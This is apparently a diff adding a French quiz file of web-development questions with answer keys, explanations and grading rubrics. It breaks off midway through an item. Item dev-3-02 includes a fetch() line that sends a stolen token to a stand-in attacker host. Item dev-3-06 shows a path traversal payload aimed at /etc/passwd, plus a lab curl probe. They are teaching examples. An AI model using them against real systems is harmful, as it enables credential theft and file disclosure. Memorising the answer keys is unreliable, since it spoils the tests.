@@ -1,0 +1,590 @@
+{
+  "domain": "dev",
+  "questions": [
+    {
+      "id": "dev-1-01", "subdomain": "HTTP", "level": 1, "type": "single_choice", "format": "single",
+      "prompt": "Que signifie le code de réponse HTTP 404 ?",
+      "choices": [
+        {"text": "La ressource demandée est introuvable sur le serveur", "correct": true, "why": "404 Not Found."},
+        {"text": "Erreur interne du serveur", "why": "C'est 500."},
+        {"text": "Accès interdit", "why": "C'est 403."},
+        {"text": "Requête réussie", "why": "C'est 200."}
+      ],
+      "expected": "404 Not Found.",
+      "explanation": "Familles : 1xx information, 2xx succès (200 OK, 201 Created, 204 No Content), 3xx redirection (301, 302, 304), 4xx erreur du client (400, 401 non authentifié, 403 interdit, 404, 429 trop de requêtes), 5xx erreur du serveur (500, 502 Bad Gateway, 503, 504 Gateway Timeout).",
+      "example": "curl -I https://exemple.fr/inexistant → HTTP/2 404",
+      "command": "curl -sI https://exemple.fr/page | head -1",
+      "pitfall": "Renvoyer 200 avec un message d'erreur dans la page : les clients et les outils de supervision ne détectent pas l'erreur.",
+      "followup": "Quelle est la différence entre 401 et 403 ?",
+      "skills": ["HTTP"], "sources": ["RFC 9110"]
+    },
+    {
+      "id": "dev-1-02", "subdomain": "HTML", "level": 1, "type": "single_choice", "format": "single",
+      "prompt": "Quel est le rôle respectif de HTML, CSS et JavaScript dans une page web ?",
+      "choices": [
+        {"text": "HTML structure le contenu, CSS le met en forme, JavaScript ajoute le comportement interactif", "correct": true, "why": "Séparation structure / présentation / comportement."},
+        {"text": "HTML gère la base de données, CSS le serveur, JavaScript le design", "why": "Faux."},
+        {"text": "Les trois sont des langages serveur", "why": "Ils sont interprétés par le navigateur."},
+        {"text": "CSS est un langage de programmation pour les calculs", "why": "CSS est un langage de style."}
+      ],
+      "expected": "HTML = structure/sémantique ; CSS = présentation ; JavaScript = interactivité/logique côté client.",
+      "explanation": "Une page bien conçue utilise des balises sémantiques (header, nav, main, article, button) pour l'accessibilité et le référencement, le CSS pour la mise en page (flexbox, grid), et JavaScript pour les interactions. Tout ce qui est côté client est visible et modifiable par l'utilisateur.",
+      "example": "<button class=\"primary\" id=\"save\">Enregistrer</button> + CSS .primary { … } + JS document.getElementById('save').addEventListener('click', …)",
+      "command": "# Outils de développement du navigateur : F12 (Elements, Console, Network)",
+      "pitfall": "Faire confiance à une vérification faite seulement en JavaScript côté client.",
+      "followup": "Pourquoi utiliser <button> plutôt qu'une <div> cliquable ?",
+      "skills": ["HTML", "CSS", "JavaScript"], "sources": ["https://developer.mozilla.org/fr/docs/Learn"]
+    },
+    {
+      "id": "dev-1-03", "subdomain": "Git", "level": 1, "type": "single_choice", "format": "single",
+      "prompt": "Que fait la commande « git commit » ?",
+      "choices": [
+        {"text": "Elle enregistre dans l'historique local un instantané des modifications préparées (indexées avec git add)", "correct": true, "why": "Le commit est local."},
+        {"text": "Elle envoie le code sur GitHub", "why": "C'est git push."},
+        {"text": "Elle télécharge les modifications des autres", "why": "C'est git pull/fetch."},
+        {"text": "Elle supprime les fichiers modifiés", "why": "Faux."}
+      ],
+      "expected": "Créer un instantané local des changements indexés, avec un message.",
+      "explanation": "Cycle : modifier → git add (indexer) → git commit (enregistrer localement) → git push (publier). Chaque commit a un identifiant (hash), un auteur, un message et un parent : c'est l'historique.",
+      "example": "git add app.py && git commit -m \"Corrige la validation de l'e-mail\"",
+      "command": "git status\ngit add -p\ngit commit -m \"message clair\"\ngit log --oneline -5",
+      "pitfall": "Committer des secrets (.env, clés) : ils restent dans l'historique même après suppression.",
+      "followup": "Comment retirer un secret committé par erreur, et pourquoi faut-il surtout le révoquer ?",
+      "skills": ["Git"], "sources": ["https://git-scm.com/book/fr/v2"]
+    },
+    {
+      "id": "dev-1-04", "subdomain": "JSON", "level": 1, "type": "error_identification", "format": "single",
+      "prompt": "Pourquoi ce document n'est-il pas un JSON valide ?",
+      "context": "{\n  'nom': 'Alice',\n  \"age\": 30,\n  \"langages\": [\"Python\", \"Bash\",],\n}",
+      "choices": [
+        {"text": "Les chaînes doivent être entre guillemets doubles et les virgules finales sont interdites", "correct": true, "why": "'nom' et les virgules après \"Bash\" et le tableau sont invalides."},
+        {"text": "Les nombres doivent être entre guillemets", "why": "30 est un nombre JSON valide."},
+        {"text": "Les tableaux sont interdits en JSON", "why": "Les tableaux sont autorisés."},
+        {"text": "Il manque un point-virgule à la fin", "why": "JSON n'utilise pas de point-virgule."}
+      ],
+      "expected": "Guillemets simples et virgules finales interdits en JSON.",
+      "explanation": "JSON accepte : objets {}, tableaux [], chaînes en guillemets doubles, nombres, true/false/null. Pas de commentaires, pas de virgule finale, pas de guillemets simples. jq ou python -m json.tool valident un document.",
+      "example": "python3 -m json.tool fichier.json → Expecting property name enclosed in double quotes: line 2 column 3",
+      "command": "python3 -m json.tool data.json\njq . data.json",
+      "pitfall": "Construire du JSON par concaténation de chaînes au lieu d'utiliser json.dumps (risque de JSON invalide ou d'injection).",
+      "followup": "Quelle différence entre JSON et un objet JavaScript ?",
+      "skills": ["JSON"], "sources": ["RFC 8259"]
+    },
+    {
+      "id": "dev-1-05", "subdomain": "Python", "level": 1, "type": "command_analysis", "format": "numeric",
+      "prompt": "Qu'affiche ce code Python ?",
+      "context": "total = 0\nfor n in range(1, 5):\n    total += n\nprint(total)",
+      "accept": [10],
+      "expected": "10",
+      "explanation": "range(1, 5) produit 1, 2, 3, 4 (la borne de fin est exclue). 1 + 2 + 3 + 4 = 10.",
+      "example": "list(range(1, 5)) → [1, 2, 3, 4]",
+      "command": "python3 -c \"print(sum(range(1, 5)))\"",
+      "pitfall": "Oublier que la borne supérieure de range est exclue (erreur « off-by-one »).",
+      "followup": "Comment obtenir la somme de 1 à 100 inclus ?",
+      "skills": ["Python", "Boucles"], "sources": ["https://docs.python.org/fr/3/library/stdtypes.html#range"]
+    },
+    {
+      "id": "dev-1-06", "subdomain": "Architecture client-serveur", "level": 1, "type": "single_choice", "format": "single",
+      "prompt": "Dans une application web, où doit se faire la vérification des droits d'un utilisateur ?",
+      "choices": [
+        {"text": "Côté serveur, à chaque requête", "correct": true, "why": "Le client est sous le contrôle de l'utilisateur."},
+        {"text": "Côté client, en masquant les boutons", "why": "Masquer un bouton n'empêche pas d'envoyer la requête."},
+        {"text": "Dans le CSS", "why": "Sans rapport."},
+        {"text": "Ce n'est pas nécessaire si le site est en HTTPS", "why": "HTTPS ne gère pas les droits."}
+      ],
+      "expected": "Côté serveur, systématiquement.",
+      "explanation": "Le navigateur, ses requêtes et son JavaScript peuvent être modifiés par l'utilisateur (outils de développement, proxy comme Burp). Les contrôles côté client améliorent l'ergonomie ; seuls les contrôles côté serveur assurent la sécurité.",
+      "example": "Un bouton « Supprimer » caché pour un non-admin, mais l'API DELETE /users/12 accepte la requête : faille.",
+      "command": "curl -X DELETE https://api.exemple.fr/users/12 -H 'Authorization: Bearer <jeton_non_admin>'   # doit renvoyer 403",
+      "pitfall": "Faire confiance aux champs cachés d'un formulaire (prix, rôle, identifiant).",
+      "followup": "Comment tester automatiquement que chaque route vérifie les droits ?",
+      "skills": ["Architecture web", "Sécurité"], "sources": ["OWASP Top 10 A01:2021"]
+    },
+    {
+      "id": "dev-2-01", "subdomain": "Git", "level": 2, "type": "comparison", "format": "single",
+      "prompt": "Quelle est la différence entre « git fetch » et « git pull » ?",
+      "choices": [
+        {"text": "fetch télécharge les nouveautés du dépôt distant sans toucher à ta branche ; pull fait fetch puis fusionne (ou rebase) dans ta branche", "correct": true, "why": "pull = fetch + merge/rebase."},
+        {"text": "fetch envoie, pull reçoit", "why": "C'est push qui envoie."},
+        {"text": "Ce sont des synonymes", "why": "Faux."},
+        {"text": "pull ne fonctionne qu'avec GitHub", "why": "Il fonctionne avec tout dépôt distant."}
+      ],
+      "expected": "fetch = récupérer sans intégrer ; pull = récupérer et intégrer.",
+      "explanation": "git fetch permet d'inspecter ce qui a changé (git log HEAD..origin/main) avant de décider. git pull --rebase réapplique tes commits locaux au-dessus de la branche distante pour un historique linéaire.",
+      "example": "git fetch && git log --oneline HEAD..origin/main",
+      "command": "git fetch origin\ngit diff HEAD origin/main\ngit pull --rebase",
+      "pitfall": "Faire git pull avec des modifications non committées et se retrouver en conflit sans comprendre pourquoi.",
+      "followup": "Quand préférer merge plutôt que rebase ?",
+      "skills": ["Git"], "sources": ["https://git-scm.com/docs/git-pull"]
+    },
+    {
+      "id": "dev-2-02", "subdomain": "SQL", "level": 2, "type": "technical", "format": "text",
+      "prompt": "Écris la requête SQL qui renvoie le nom et l'e-mail des utilisateurs dont la ville est « Lyon », triés par nom.",
+      "accept": ["select\\s+(nom|name)\\s*,\\s*(e-?mail)\\s+from\\s+\\w+\\s+where\\s+(ville|city)\\s*=\\s*'lyon'\\s+order\\s+by\\s+(nom|name)"],
+      "partial": [{"pattern": "select.*from.*where.*lyon", "hint": "Le filtrage est bon ; pense au tri ORDER BY nom et à ne sélectionner que les colonnes demandées."}],
+      "expected": "SELECT nom, email FROM utilisateurs WHERE ville = 'Lyon' ORDER BY nom;",
+      "explanation": "SELECT choisit les colonnes, FROM la table, WHERE filtre les lignes, ORDER BY trie (ASC par défaut). Éviter SELECT * en production : on transfère des colonnes inutiles et l'on peut exposer des données sensibles. Dans une application, la valeur 'Lyon' doit être passée en paramètre.",
+      "example": "cur.execute(\"SELECT nom, email FROM utilisateurs WHERE ville = ? ORDER BY nom\", (ville,))",
+      "command": "sqlite3 app.db \"SELECT nom, email FROM utilisateurs WHERE ville = 'Lyon' ORDER BY nom;\"",
+      "pitfall": "Concaténer la valeur saisie par l'utilisateur dans la requête (injection SQL).",
+      "followup": "Comment compter le nombre d'utilisateurs par ville ?",
+      "skills": ["SQL"], "sources": ["https://www.sqlite.org/lang_select.html"]
+    },
+    {
+      "id": "dev-2-03", "subdomain": "API REST", "level": 2, "type": "single_choice", "format": "single",
+      "prompt": "Dans une API REST, quelle méthode HTTP est appropriée pour créer une nouvelle ressource « commande » ?",
+      "choices": [
+        {"text": "POST /orders", "correct": true, "why": "POST sur la collection crée une ressource (réponse 201 + en-tête Location)."},
+        {"text": "GET /orders/create", "why": "GET ne doit jamais modifier l'état du serveur."},
+        {"text": "DELETE /orders", "why": "DELETE supprime."},
+        {"text": "HEAD /orders", "why": "HEAD récupère les en-têtes."}
+      ],
+      "expected": "POST /orders → 201 Created.",
+      "explanation": "Conventions REST : GET (lire, sûr et idempotent), POST (créer, non idempotent), PUT (remplacer, idempotent), PATCH (modifier partiellement), DELETE (supprimer, idempotent). L'idempotence compte : un client peut rejouer PUT/DELETE après une coupure réseau sans effet de bord.",
+      "example": "POST /orders {\"product\": 12, \"qty\": 2} → 201 Created, Location: /orders/981",
+      "command": "curl -X POST https://api.exemple.fr/orders -H 'Content-Type: application/json' -d '{\"product\":12,\"qty\":2}'",
+      "pitfall": "Utiliser GET pour des actions (/deleteUser?id=3) : préchargement des liens, robots et CSRF déclenchent l'action.",
+      "followup": "Comment rendre un POST de paiement sûr face aux doubles envois (clé d'idempotence) ?",
+      "skills": ["API REST", "HTTP"], "sources": ["RFC 9110"]
+    },
+    {
+      "id": "dev-2-04", "subdomain": "Cookies et sessions", "level": 2, "type": "multiple_choice", "format": "multiple",
+      "prompt": "Quels attributs de cookie renforcent la sécurité d'un cookie de session ?",
+      "choices": [
+        {"text": "HttpOnly : inaccessible au JavaScript", "correct": true, "why": "Limite le vol de session par XSS."},
+        {"text": "Secure : envoyé uniquement en HTTPS", "correct": true, "why": "Empêche l'envoi en clair."},
+        {"text": "SameSite=Lax ou Strict", "correct": true, "why": "Limite l'envoi dans les requêtes intersites (CSRF)."},
+        {"text": "Expires dans 10 ans", "why": "Une session longue augmente la fenêtre d'exploitation d'un vol."},
+        {"text": "Stocker le mot de passe dans le cookie", "why": "À ne jamais faire."}
+      ],
+      "expected": "HttpOnly, Secure, SameSite (+ durée limitée, préfixe __Host-).",
+      "explanation": "Le cookie de session est l'équivalent temporaire d'un mot de passe. Bonnes pratiques : identifiant aléatoire long, régénéré à la connexion (anti-fixation), expiration raisonnable, invalidation côté serveur à la déconnexion, préfixe __Host- (Secure, Path=/, sans Domain).",
+      "example": "Set-Cookie: __Host-sid=8f3c…; Path=/; Secure; HttpOnly; SameSite=Lax",
+      "command": "curl -sI https://exemple.fr/login | grep -i set-cookie",
+      "pitfall": "Ne pas régénérer l'identifiant de session après la connexion (fixation de session).",
+      "followup": "Qu'est-ce qu'une attaque par fixation de session ?",
+      "skills": ["Sessions", "Cookies", "Sécurité web"], "sources": ["RFC 6265", "OWASP Session Management Cheat Sheet"]
+    },
+    {
+      "id": "dev-2-05", "subdomain": "Python", "level": 2, "type": "error_identification", "format": "single",
+      "prompt": "Ce code doit ajouter un élément à une liste neuve à chaque appel. Pourquoi le deuxième appel affiche-t-il ['a', 'b'] ?",
+      "context": "def ajouter(element, liste=[]):\n    liste.append(element)\n    return liste\n\nprint(ajouter('a'))\nprint(ajouter('b'))",
+      "choices": [
+        {"text": "La valeur par défaut [] est créée une seule fois à la définition de la fonction et partagée entre les appels", "correct": true, "why": "Piège classique des arguments par défaut mutables."},
+        {"text": "append ajoute toujours deux éléments", "why": "Faux."},
+        {"text": "print modifie la liste", "why": "Faux."},
+        {"text": "C'est un bug de Python", "why": "C'est le comportement documenté."}
+      ],
+      "expected": "Argument par défaut mutable évalué une seule fois : utiliser liste=None puis liste = [] if liste is None else liste.",
+      "explanation": "Les valeurs par défaut sont évaluées lors de l'exécution de l'instruction def. Un objet mutable (liste, dict) est donc partagé par tous les appels qui n'ont pas fourni l'argument.",
+      "example": "def ajouter(element, liste=None):\n    if liste is None:\n        liste = []\n    liste.append(element)\n    return liste",
+      "command": "python3 -c \"def f(x, l=[]): l.append(x); return l\nprint(f(1), f(2))\"",
+      "pitfall": "Utiliser un dict ou une liste comme valeur par défaut d'un paramètre.",
+      "followup": "Que se passe-t-il avec un argument par défaut datetime.now() ?",
+      "skills": ["Python", "Débogage"], "sources": ["https://docs.python.org/fr/3/reference/compound_stmts.html#function-definitions"]
+    },
+    {
+      "id": "dev-2-06", "subdomain": "Structures de données", "level": 2, "type": "comparison", "format": "single",
+      "prompt": "Tu dois vérifier très souvent si un identifiant fait partie d'un ensemble de 1 million d'identifiants. Quelle structure Python choisir ?",
+      "choices": [
+        {"text": "Un set : test d'appartenance en temps moyen O(1)", "correct": true, "why": "Table de hachage."},
+        {"text": "Une liste : test en O(1)", "why": "« x in liste » est en O(n) : parcours séquentiel."},
+        {"text": "Un tuple, plus rapide qu'une liste pour la recherche", "why": "Aussi O(n)."},
+        {"text": "Une chaîne de caractères concaténée", "why": "Lent et source d'erreurs (correspondances partielles)."}
+      ],
+      "expected": "set (ou dict si l'on associe des valeurs).",
+      "explanation": "set et dict reposent sur des tables de hachage : appartenance, ajout et suppression en O(1) en moyenne. Une liste doit être parcourue. Sur 1 million d'éléments et des milliers de tests, la différence se compte en secondes contre en heures.",
+      "example": "ids = set(load_ids()); if user_id in ids: …",
+      "command": "python3 -m timeit -s \"l=list(range(10**6)); s=set(l)\" \"999999 in l\"\npython3 -m timeit -s \"l=list(range(10**6)); s=set(l)\" \"999999 in s\"",
+      "pitfall": "Choisir une structure sans penser à l'opération la plus fréquente.",
+      "followup": "Pourquoi les éléments d'un set doivent-ils être hachables (immuables) ?",
+      "skills": ["Structures de données", "Complexité"], "sources": ["https://wiki.python.org/moin/TimeComplexity"]
+    },
+    {
+      "id": "dev-3-01", "subdomain": "Bases de données", "level": 3, "type": "technical", "format": "text",
+      "prompt": "Écris la requête SQL qui affiche, pour chaque client, son nom et le montant total de ses commandes (tables clients(id, nom) et commandes(id, client_id, montant)), y compris les clients sans commande.",
+      "accept": ["select.*nom.*sum\\s*\\(.*montant.*\\).*from\\s+clients.*left\\s+(outer\\s+)?join\\s+commandes.*on.*client_id.*group\\s+by", "select.*nom.*(coalesce|ifnull)\\s*\\(\\s*sum.*from\\s+clients.*left\\s+(outer\\s+)?join.*group\\s+by"],
+      "partial": [{"pattern": "select.*sum.*join.*group\\s+by", "hint": "Bonne agrégation, mais un INNER JOIN exclut les clients sans commande : utilise LEFT JOIN."}],
+      "expected": "SELECT c.nom, COALESCE(SUM(o.montant), 0) AS total FROM clients c LEFT JOIN commandes o ON o.client_id = c.id GROUP BY c.id, c.nom;",
+      "explanation": "LEFT JOIN conserve toutes les lignes de la table de gauche (clients) même sans correspondance ; SUM sur aucune ligne renvoie NULL, d'où COALESCE(…, 0). GROUP BY regroupe par client (inclure l'identifiant évite de fusionner deux clients homonymes).",
+      "example": "Alice 350.00 / Bob 0",
+      "command": "sqlite3 shop.db \"SELECT c.nom, COALESCE(SUM(o.montant),0) FROM clients c LEFT JOIN commandes o ON o.client_id=c.id GROUP BY c.id;\"",
+      "pitfall": "Utiliser un INNER JOIN et « perdre » silencieusement les clients sans commande.",
+      "followup": "Comment n'afficher que les clients dont le total dépasse 1 000 € (HAVING) ?",
+      "skills": ["SQL", "Jointures", "Agrégation"], "sources": ["https://www.postgresql.org/docs/current/tutorial-join.html"]
+    },
+    {
+      "id": "dev-3-02", "subdomain": "Authentification", "level": 3, "type": "reasoning", "format": "single",
+      "prompt": "Une application stocke le jeton JWT d'accès dans le localStorage du navigateur. Quel est le principal risque ?",
+      "choices": [
+        {"text": "Toute faille XSS permet à un script de lire le jeton et de l'exfiltrer", "correct": true, "why": "localStorage est accessible à tout JavaScript de l'origine."},
+        {"text": "Le jeton est envoyé automatiquement à tous les sites", "why": "localStorage n'est pas envoyé automatiquement (contrairement aux cookies)."},
+        {"text": "Le localStorage est effacé à chaque rechargement", "why": "Il est persistant."},
+        {"text": "Aucun risque si le JWT est signé", "why": "La signature empêche la modification, pas le vol."}
+      ],
+      "expected": "Vol du jeton par XSS. Alternatives : cookie HttpOnly+Secure+SameSite, jetons d'accès courts, rotation des refresh tokens, CSP stricte.",
+      "explanation": "Un JWT signé garantit l'intégrité, pas la confidentialité ni l'absence de vol. Une fois volé, il est utilisable jusqu'à expiration et n'est généralement pas révocable sans mécanisme serveur. D'où des durées courtes et une réduction de la surface XSS.",
+      "example": "fetch('https://attaquant.example/?t=' + localStorage.getItem('token'))",
+      "command": "# Décoder (sans vérifier) un JWT : cut -d. -f2 <<< \"$JWT\" | base64 -d 2>/dev/null",
+      "pitfall": "Accepter l'algorithme « none » ou ne pas vérifier la signature d'un JWT côté serveur.",
+      "followup": "Pourquoi le contenu d'un JWT n'est-il pas confidentiel ?",
+      "skills": ["Authentification", "JWT", "Sécurité web"], "sources": ["RFC 7519", "OWASP JWT Cheat Sheet"]
+    },
+    {
+      "id": "dev-3-03", "subdomain": "Programmation orientée objet", "level": 3, "type": "reasoning", "format": "single",
+      "prompt": "Une classe Rapport sait calculer des statistiques, générer un PDF, envoyer un e-mail et écrire en base de données. Quel principe de conception est violé ?",
+      "choices": [
+        {"text": "Le principe de responsabilité unique (SRP) : une classe devrait avoir une seule raison de changer", "correct": true, "why": "Quatre responsabilités distinctes."},
+        {"text": "L'encapsulation", "why": "Rien n'indique un accès direct aux attributs internes."},
+        {"text": "Le polymorphisme", "why": "Sans rapport."},
+        {"text": "Aucun, c'est une bonne pratique de tout regrouper", "why": "Cela rend le code difficile à tester et à faire évoluer."}
+      ],
+      "expected": "SRP (SOLID). Séparer : calcul (StatsCalculator), rendu (PdfRenderer), envoi (Mailer), persistance (ReportRepository).",
+      "explanation": "Une classe qui fait tout est difficile à tester (il faut un serveur mail pour tester un calcul) et fragile (changer le format PDF risque de casser l'enregistrement). Séparer les responsabilités permet de tester chaque partie isolément et de remplacer une implémentation (ex. envoi par Slack).",
+      "example": "C'est le même principe qui sépare l'interface, le moteur pédagogique et la base de données de CyberMind.",
+      "command": "# Indice : une classe dont le nom finit par Manager/Helper et qui grossit sans cesse",
+      "pitfall": "Découper à l'excès en classes minuscules sans cohérence.",
+      "followup": "Qu'est-ce que l'injection de dépendances et en quoi aide-t-elle les tests ?",
+      "skills": ["POO", "Conception", "SOLID"], "sources": ["Robert C. Martin, Clean Architecture"]
+    },
+    {
+      "id": "dev-3-04", "subdomain": "Débogage", "level": 3, "type": "practical", "format": "rubric",
+      "prompt": "Une fonction Python renvoie parfois un mauvais résultat en production, mais jamais sur ton poste. Décris ta méthode de débogage.",
+      "rubric": [
+        {"label": "Reproduire : récupérer les entrées réelles/contexte (logs, données)", "weight": 3, "any": ["reproduire", "reproduction", "donnees de production", "entrees", "contexte"]},
+        {"label": "Comparer les environnements (versions, config, fuseau, locale, données)", "weight": 2, "any": ["version", "environnement", "configuration", "fuseau", "locale", "dependance"]},
+        {"label": "Journalisation ciblée / traces", "weight": 2, "any": ["log", "journalis", "trace"]},
+        {"label": "Écrire un test qui reproduit le bug avant de corriger", "weight": 2, "any": ["test", "pytest", "cas de test"]},
+        {"label": "Outils : débogueur (pdb), bisection (git bisect)", "weight": 1, "any": ["pdb", "debogueur", "breakpoint", "bisect"]}
+      ],
+      "min_words": 30,
+      "expected": "Collecter les entrées et le contexte exacts du cas en erreur (journaux, identifiants, horodatage) ; comparer les environnements (versions des dépendances, variables de configuration, fuseau horaire, locale, volume/forme des données, concurrence) ; ajouter une journalisation ciblée ; reproduire localement et écrire un test qui échoue ; corriger ; vérifier que le test passe ; éventuellement git bisect pour trouver le commit fautif.",
+      "explanation": "Un bug non reproductible est presque toujours lié à une différence de données, d'environnement ou de concurrence. La méthode scientifique (hypothèse → expérience → observation) et le test de non-régression évitent les corrections au hasard.",
+      "example": "Le bug n'apparaissait qu'en production, en fuseau Europe/Paris, lors du passage à l'heure d'été.",
+      "command": "python3 -m pytest -k test_cas_reel -x\nbreakpoint()   # dans le code\ngit bisect start; git bisect bad; git bisect good v1.4",
+      "pitfall": "Modifier le code en production pour « voir ce qui se passe ».",
+      "followup": "Comment git bisect trouve-t-il le commit fautif en un nombre logarithmique d'étapes ?",
+      "time": 240,
+      "skills": ["Débogage", "Méthodologie", "Tests"], "sources": ["https://docs.python.org/fr/3/library/pdb.html"]
+    },
+    {
+      "id": "dev-3-05", "subdomain": "Algorithmes", "level": 3, "type": "reasoning", "format": "single",
+      "prompt": "Quelle est la complexité de ce code, pour une liste de n éléments ?",
+      "context": "def doublons(liste):\n    for i in range(len(liste)):\n        for j in range(i + 1, len(liste)):\n            if liste[i] == liste[j]:\n                return True\n    return False",
+      "choices": [
+        {"text": "O(n²) ; une version avec un set est en O(n)", "correct": true, "why": "Deux boucles imbriquées : environ n²/2 comparaisons."},
+        {"text": "O(n)", "why": "Il y a deux boucles imbriquées."},
+        {"text": "O(log n)", "why": "Aucune division de l'espace de recherche."},
+        {"text": "O(1)", "why": "Le temps dépend de n."}
+      ],
+      "expected": "O(n²) ; mieux : len(set(liste)) != len(liste) ou un parcours avec un set de vus, en O(n).",
+      "explanation": "Pour n = 100 000, n²/2 = 5 milliards de comparaisons (plusieurs minutes en Python) contre 100 000 opérations avec un set. La notation O décrit la croissance du coût quand n augmente.",
+      "example": "def doublons(liste):\n    vus = set()\n    for x in liste:\n        if x in vus:\n            return True\n        vus.add(x)\n    return False",
+      "command": "python3 -m timeit -s \"import random; l=random.sample(range(10**7), 20000)\" \"len(set(l)) != len(l)\"",
+      "pitfall": "Tester uniquement sur de petites données et découvrir le problème en production.",
+      "followup": "Quelle est la complexité d'un tri, et quand trier avant de chercher est-il intéressant ?",
+      "skills": ["Algorithmes", "Complexité"], "sources": ["https://wiki.python.org/moin/TimeComplexity"]
+    },
+    {
+      "id": "dev-3-06", "subdomain": "PHP", "level": 3, "type": "error_identification", "format": "single",
+      "prompt": "Quel est le problème de sécurité de ce code PHP de téléchargement de fichier ?",
+      "context": "<?php\n$file = $_GET['file'];\nreadfile('/var/www/docs/' . $file);",
+      "choices": [
+        {"text": "Path traversal : ?file=../../../etc/passwd permet de lire n'importe quel fichier lisible par le serveur web", "correct": true, "why": "Le chemin n'est ni normalisé ni restreint."},
+        {"text": "Injection SQL", "why": "Pas de SQL."},
+        {"text": "XSS", "why": "Le fichier est renvoyé tel quel, ce n'est pas le problème principal."},
+        {"text": "Aucun, readfile est sécurisé", "why": "readfile lit ce qu'on lui donne."}
+      ],
+      "expected": "Traversée de répertoires. Correction : liste blanche d'identifiants, ou basename() + realpath() et vérification que le chemin résolu reste sous /var/www/docs/.",
+      "explanation": "La concaténation d'une entrée utilisateur dans un chemin permet de remonter l'arborescence avec ../. La meilleure défense est de ne pas utiliser de chemin fourni par l'utilisateur (identifiant → fichier via une table). Sinon : normaliser avec realpath et vérifier le préfixe.",
+      "example": "$base = realpath('/var/www/docs');\n$path = realpath($base . '/' . basename($_GET['file']));\nif ($path === false || strpos($path, $base . '/') !== 0) { http_response_code(404); exit; }\nreadfile($path);",
+      "command": "curl 'https://site.lab/download.php?file=../../../etc/hostname'   # lab uniquement",
+      "pitfall": "Filtrer seulement la chaîne « ../ » (contournable par encodage, ..\\, ....//).",
+      "followup": "Pourquoi exécuter PHP sous un utilisateur dédié aux droits limités réduit-il l'impact de cette faille ?",
+      "skills": ["PHP", "Sécurité web", "Path traversal"], "sources": ["https://owasp.org/www-community/attacks/Path_Traversal"]
+    },
+    {
+      "id": "dev-3-07", "subdomain": "JavaScript", "level": 3, "type": "command_analysis", "format": "single",
+      "prompt": "Dans quel ordre s'affichent les messages ?",
+      "context": "console.log('A');\nsetTimeout(() => console.log('B'), 0);\nPromise.resolve().then(() => console.log('C'));\nconsole.log('D');",
+      "choices": [
+        {"text": "A, D, C, B", "correct": true, "why": "Code synchrone, puis microtâches (promesses), puis macrotâches (setTimeout)."},
+        {"text": "A, B, C, D", "why": "setTimeout(…, 0) n'est pas exécuté immédiatement."},
+        {"text": "A, D, B, C", "why": "Les microtâches passent avant les tâches du timer."},
+        {"text": "A, C, D, B", "why": "Le .then n'interrompt pas le code synchrone."}
+      ],
+      "expected": "A D C B.",
+      "explanation": "La boucle d'événements exécute d'abord tout le code synchrone, puis vide la file des microtâches (promesses, queueMicrotask), puis prend la tâche suivante (timers, événements). Comprendre cet ordre est essentiel pour déboguer du code asynchrone.",
+      "example": "Un rendu qui affiche une donnée « undefined » parce qu'il lit la valeur avant la résolution de la promesse.",
+      "command": "node -e \"console.log('A');setTimeout(()=>console.log('B'),0);Promise.resolve().then(()=>console.log('C'));console.log('D')\"",
+      "pitfall": "Croire que setTimeout(fn, 0) exécute fn immédiatement.",
+      "followup": "Quelle différence entre async/await et .then() du point de vue de la boucle d'événements ?",
+      "skills": ["JavaScript", "Asynchrone"], "sources": ["https://developer.mozilla.org/fr/docs/Web/JavaScript/Event_loop"]
+    },
+    {
+      "id": "dev-4-01", "subdomain": "Sécurité Web", "level": 4, "type": "case_study", "format": "rubric",
+      "prompt": "Tu développes un formulaire d'inscription et de connexion en Python (Flask/Django). Liste les mesures de sécurité indispensables côté serveur.",
+      "rubric": [
+        {"label": "Hachage des mots de passe (Argon2id/bcrypt) — jamais en clair ni chiffré", "weight": 3, "any": ["argon2", "bcrypt", "scrypt", "hach"]},
+        {"label": "Protection force brute (limitation de débit, verrouillage progressif)", "weight": 2, "any": ["rate limit", "limitation", "force brute", "verrouill", "captcha"]},
+        {"label": "Protection CSRF et cookies de session sécurisés", "weight": 2, "any": ["csrf", "httponly", "samesite", "secure"]},
+        {"label": "Régénération de session à la connexion / invalidation à la déconnexion", "weight": 1, "any": ["regener", "fixation", "invalid", "deconnexion"]},
+        {"label": "Messages d'erreur génériques (pas d'énumération de comptes)", "weight": 1, "any": ["generique", "enumeration", "meme message"]},
+        {"label": "Validation des entrées et requêtes paramétrées / ORM", "weight": 1, "any": ["validation", "parametr", "orm", "injection"]},
+        {"label": "HTTPS obligatoire, MFA en option, politique de mot de passe (longueur, listes de mots de passe compromis)", "weight": 1, "any": ["https", "tls", "mfa", "longueur", "compromis", "hibp"]}
+      ],
+      "min_words": 40,
+      "expected": "Mots de passe hachés avec Argon2id/bcrypt ; politique fondée sur la longueur (≥ 12) et le refus des mots de passe compromis ; limitation de débit et verrouillage progressif ; jetons CSRF ; cookies Secure/HttpOnly/SameSite ; régénération de l'identifiant de session à la connexion ; messages d'erreur identiques pour utilisateur inconnu ou mot de passe faux ; requêtes paramétrées/ORM et validation des entrées ; HTTPS partout ; MFA proposée ; journalisation des connexions.",
+      "explanation": "Ces mesures couvrent les attaques les plus fréquentes sur l'authentification : vol de base de données, force brute/credential stuffing, CSRF, vol et fixation de session, énumération de comptes. Les frameworks fournissent la plupart de ces protections : il faut les activer et ne pas les contourner.",
+      "example": "Django : PASSWORD_HASHERS avec Argon2PasswordHasher en tête, CSRF_COOKIE_SECURE=True, SESSION_COOKIE_HTTPONLY=True.",
+      "command": "pip install argon2-cffi\npython3 -c \"from argon2 import PasswordHasher; print(PasswordHasher().hash('exemple'))\"",
+      "pitfall": "Écrire son propre système d'authentification au lieu d'utiliser celui, éprouvé, du framework.",
+      "followup": "Comment vérifier qu'un mot de passe figure dans une fuite connue sans l'envoyer (k-anonymity) ?",
+      "time": 300,
+      "skills": ["Développement sécurisé", "Authentification"], "sources": ["OWASP ASVS v4 — V2", "NIST SP 800-63B"]
+    },
+    {
+      "id": "dev-4-02", "subdomain": "Bases de données", "level": 4, "type": "diagnostic", "format": "rubric",
+      "prompt": "Une page de liste de commandes met 12 secondes à s'afficher alors que la table ne contient que 200 000 lignes. Comment trouves-tu et corriges-tu la cause ?",
+      "rubric": [
+        {"label": "Mesurer : identifier la ou les requêtes lentes (logs, profiler, APM)", "weight": 2, "any": ["mesur", "slow query", "requete lente", "profil", "apm", "log"]},
+        {"label": "EXPLAIN / plan d'exécution (scan complet ?)", "weight": 3, "any": ["explain", "plan d'execution", "full scan", "seq scan", "scan complet"]},
+        {"label": "Index adapté aux filtres/tri", "weight": 2, "any": ["index"]},
